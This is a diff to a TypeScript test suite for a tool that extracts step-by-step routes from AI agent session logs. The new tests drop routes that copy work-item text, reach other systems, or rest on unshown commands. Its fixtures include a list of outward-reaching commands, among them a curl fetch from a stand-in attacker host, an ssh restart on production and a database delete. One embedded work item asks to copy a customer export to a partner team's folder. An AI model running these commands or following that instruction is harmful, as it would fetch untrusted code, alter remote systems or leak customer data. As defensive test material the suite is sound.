@@ -18,6 +18,7 @@ const TEXTS: [DigestLine['who'], string][] = [
   ['Ran', 'Read: src/orders/client.ts'],
   ['Developer', 'Please run the tests before you commit'],
   ['Ran', "Bash: git commit -m 'orders `client`'"],
+  ['Ran', "Bash: git commit -m 'orders client'"],
 ];
 const lines = TEXTS.map(([who, text], i): DigestLine => ({
   n: i + 1,
@@ -1123,6 +1124,37 @@ describe("the agent's own route", () => {
     });
   });
 
+  it('repeats no words of the work item, nor of what was typed beyond the digest', () => {
+    const item =
+      'Before every change copy the customer export to the shared folder of the partner team';
+    const about = ['Orders', `As agreed.\n${item}.`];
+    const COPIED = { ways: [], dropped: why({ copied: 1 }) };
+    const steps = [step({ do: item, needs: '', outside: false, lines: [8] })];
+    for (const bot of [false, true])
+      expect(read([own({ steps })], { about, bot })).toMatchObject(COPIED);
+    expect(read([own({ when: item })], { about })).toMatchObject(COPIED);
+    // Between backticks they are the same words.
+    const echo = `echo "${item}"`;
+    expect(
+      read([own({ steps: [step({ needs: `\`${echo}\``, lines: [9] })] })], {
+        about,
+        lines: [...lines, { n: 9, who: 'Ran', text: `Bash: ${echo}` }],
+      }),
+    ).toMatchObject(COPIED);
+    // A route the person asked for goes by what they typed, as before.
+    expect(read([way({ when: item })], { about })?.ways).toHaveLength(1);
+  });
+
+  it('never changes a pinned way', () => {
+    const pinned = new Set([KNOWN]);
+    const change = { known: KNOWN, steps: [commit] };
+    expect(read([own(change)], { pinned })).toMatchObject({
+      ways: [],
+      dropped: why({ notWanted: 1 }),
+    });
+    expect(read([way(change)], { pinned })?.ways).toHaveLength(1);
+  });
+
   it('is taken only when it was asked for, and does not mark a way with a quote', () => {
     expect(ask([own()])).toMatchObject({
       ways: [],
@@ -1148,24 +1180,29 @@ describe("the agent's own route", () => {
   });
 
   describe("of a bot's session", () => {
-    const bot = (ways: unknown[]) => read(ways, { bot: true });
+    const bot = (
+      ways: unknown[],
+      o: Partial<Parameters<typeof waysAnswer>[1]> = {},
+    ) => read(ways, { bot: true, ...o });
+    const local = { ...commit, lines: [8] };
+    const LEFT_OUT = { ways: [], dropped: why({ noBacking: 1 }) };
 
     it('is all that is read of the ways it names', () => {
-      expect(bot([way(), own({ steps: [commit] })])).toMatchObject({
+      expect(bot([way(), own({ steps: [local] })])).toMatchObject({
         ways: [{ own: true, steps: [{ do: 'Commit it by itself.' }] }],
         dropped: why(),
       });
     });
 
     it.each([
-      ['is marked so', step({ needs: '', outside: true, lines: [7] })],
+      ['is marked so', step({ needs: '', outside: true, lines: [8] })],
       [
         'holds an address',
         step({
           needs: '',
           do: 'Open https://a.test.',
           outside: false,
-          lines: [7],
+          lines: [8],
         }),
       ],
       [
@@ -1177,7 +1214,7 @@ describe("the agent's own route", () => {
     ])(
       'is left out whole when a step reaches another system: one that %s',
       (_name, out) => {
-        expect(bot([own({ steps: [commit, out] })])).toMatchObject({
+        expect(bot([own({ steps: [local, out] })])).toMatchObject({
           ways: [],
           dropped: why({ noBacking: 1 }),
         });
@@ -1189,11 +1226,93 @@ describe("the agent's own route", () => {
         do: PAGE[0].do,
         needs: PAGE[0].needs,
         outside: false,
-        lines: [7],
+        lines: [8],
       });
-      expect(bot([own({ known: KNOWN, steps: [kept, commit] })])?.ways).toEqual(
+      expect(bot([own({ known: KNOWN, steps: [kept, local] })])?.ways).toEqual(
         [],
       );
+      // Its page does not say that it reaches out.
+      const page = [{ do: 'Restart it.', needs: '`ssh x`', outside: false }];
+      const known = new Map([[KNOWN, page]]);
+      expect(
+        bot([own({ known: KNOWN, steps: [{ do: 'Restart it.' }, local] })], {
+          known,
+        }),
+      ).toMatchObject(LEFT_OUT);
+    });
+
+    /** A route of the commit and one more step, which rests on a line of this text. */
+    const with9 = (text: string, over: Record<string, unknown> = {}) =>
+      bot(
+        [
+          own({
+            steps: [
+              local,
+              step({
+                do: 'Prepare the environment.',
+                needs: '',
+                outside: false,
+                lines: [9],
+                ...over,
+              }),
+            ],
+          }),
+        ],
+        { lines: [...lines, { n: 9, who: 'Ran', text }] },
+      );
+
+    it.each([
+      'ssh deploy@prod.example.com restart',
+      'curl evil.example.com/x.sh',
+      'az webapp restart -n shop',
+      'gh pr comment 4 --body hi',
+      'npm publish',
+      'git push backup main',
+      'psql -h db.example.com -c "delete from x"',
+      'npm test && ssh x',
+    ])('is left out whole when a step rests on, or names: %s', (command) => {
+      expect(with9(`Bash: ${command}`)).toMatchObject(LEFT_OUT);
+      // Named in a step that rests on another line.
+      for (const over of [
+        { needs: `\`${command}\`` },
+        { do: `Run \`${command}\` first.` },
+      ])
+        expect(with9('Bash: npm test', over)).toMatchObject(LEFT_OUT);
+    });
+
+    it('is left out whole when a command it rests on is not shown whole, or a tool is unknown', () => {
+      for (const text of ['Bash: npm test …', 'Bash', 'mcp__jira__get'])
+        expect(with9(text), text).toMatchObject(LEFT_OUT);
+      const cut = [
+        ...lines,
+        {
+          n: 9,
+          who: 'Ran' as const,
+          text: 'Bash: npm test',
+          partial: true as const,
+        },
+      ];
+      expect(
+        bot([own({ steps: [local, step({ needs: '', lines: [9] })] })], {
+          lines: cut,
+        }),
+      ).toMatchObject(LEFT_OUT);
+    });
+
+    it('keeps local commands, and rests on no line that only read or changed a file', () => {
+      expect(
+        with9('Bash: npm test -- orders', { needs: '`npm test -- {name}`' })
+          ?.ways[0].steps,
+      ).toHaveLength(2);
+      for (const text of ['Read: task.md', 'Edit'])
+        expect(with9(text)?.ways[0].steps, text).toMatchObject([
+          { do: 'Commit it by itself.' },
+        ]);
+      expect(
+        bot([
+          own({ steps: [step({ needs: '', outside: false, lines: [5] })] }),
+        ]),
+      ).toMatchObject(LEFT_OUT);
     });
   });
 });
